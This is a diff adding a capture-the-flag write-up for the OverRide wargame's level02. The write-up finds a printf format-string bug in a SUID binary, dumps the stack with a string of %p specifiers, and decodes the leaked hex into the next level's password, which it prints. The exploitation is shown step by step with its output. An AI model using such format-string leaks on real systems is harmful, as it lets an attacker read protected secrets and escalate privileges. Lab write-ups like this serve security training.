@@ -1,3 +1,12 @@
+Upon login we're greeted by the usual information:
+
+```shell
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      FILE
+Partial RELRO   No canary found   NX enabled    No PIE          No RPATH   No RUNPATH   /home/users/level02/level02
+```
+
+There is a SUID binary owned by `level03` which prompts for a username, which we don't have. Let's look at the decompiled code:
+
 ```C
 int __cdecl main(int argc, const char **argv, const char **envp)
 {
@@ -53,3 +62,27 @@ int __cdecl main(int argc, const char **argv, const char **envp)
   return 0;
 }
 ```
+
+There is a `printf` that directly uses a variable, which is vulnerable to a string format attack. With this we should be able to read the contents of ptr, which has copied the contents of the **.pass** file. Let's dump the stack:
+
+```shell
+level02@OverRide:~$ ./level02
+===== [ Secure Access System v1.0 ] =====
+/***************************************\
+| You must login to access this system. |
+\**************************************/
+--[ Username: %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p %p
+--[ Password: *****************************************
+0x7fffffffe4e0 (nil) 0x25 0x2a2a2a2a2a2a2a2a 0x2a2a2a2a2a2a2a2a 0x7fffffffe6d8 0x2f7ff9a08 0x7025207025207025 0x2520702520702520 0x2070252070252070 0x7025207025207025 0x2520702520702520 0x2070252070252070 0x7025207025207025 0x2520702520702520 0x2070252070252070 0x7025207025207025 0x2520702520702520 0x2070252070252070 0x100207025 (nil) 0x756e505234376848 0x45414a3561733951 0x377a7143574e6758 0x354a35686e475873 0x48336750664b394d (nil) 0x7025207025207025 0x2520702520702520 0x2070252070252070 0x7025207025207025 0x2520702520702520 0x2070252070252070  does not have access!
+```
+
+By going through the values we can see where the contents of `ptr` are:
+
+0x756e505234376848 0x45414a3561733951 0x377a7143574e6758 0x354a35686e475873 0x48336750664b394d
+
+Now we only need to convert them into little endian and ASCII. This can be done through multiple websites [[1]](https://gchq.github.io/CyberChef/)
+
+
+![](https://cdn.discordapp.com/attachments/833692533162901504/1141423157601914900/image.png)
+
+This gives us the password: Hh74RPnuQ9sa5JAEXgNWCqz7sXGnh5J5M9KfPg3H
